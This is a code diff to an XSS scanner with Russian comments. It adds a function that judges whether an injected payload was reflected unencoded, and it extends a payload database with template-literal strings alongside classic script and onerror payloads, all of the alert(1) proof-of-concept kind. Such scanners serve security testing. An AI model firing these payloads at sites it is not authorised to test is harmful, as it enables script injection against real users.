@@ -13,7 +13,41 @@ from datetime import datetime
 # ============================================
 # БАЗА ПРОВЕРЕННЫХ ПЕЙЛОАДОВ
 # ============================================
+
+
+
+def check_xss_success(self, resp, payload, context):
+    body_lower = resp.text.lower()
+    
+    # Проверяем, что пейлоад НЕ закодирован
+    if "\\u003c" in body_lower or "&lt;" in body_lower:
+        return False, "encoded"
+    
+    # Проверяем контекст
+    if "innertext" in body_lower or "textcontent" in body_lower:
+        # innerText не выполняет HTML/JS
+        # Успех только если пейлоад содержит ${} для template literal
+        if "${" in payload and "alert" in body_lower:
+            return True, "template_literal"
+        return False, "innerText_sink"
+    
+    # Обычная проверка
+    if "onerror=alert" in body_lower or "<script>alert" in body_lower:
+        return True, "html_injection"
+    
+    return False, "not_found"
+
+
+
+
+
 PAYLOADS_DB = {
+    "javascript_string":[
+        {"payload": "${alert(1)}", "technique": "template_literal_basic"},
+        {"payload": "${alert(1)}//", "technique": "template_literal_with_comment"},
+        {"payload": "${alert(1)}//`", "technique": "template_literal_close"},
+        {"payload": "\\${alert(1)}", "technique": "escaped_template_literal"},
+    ],
     "html_tag": [
         {"payload": "<script>alert(1)</script>", "technique": "classic_script"},
         {"payload": "<img src=x onerror=alert(1)>", "technique": "img_onerror"},
@@ -498,7 +532,7 @@ class XSSScanner:
                 self.log_to_result(f"   Пейлоад: {payload}", "success")
                 self.log_to_result(f"   Техника: {technique}", "success")
                 self.log_to_result("=" * 60, "success")
-                break
+             
         
         self.testing = False
         self.start_btn.config(state="normal")
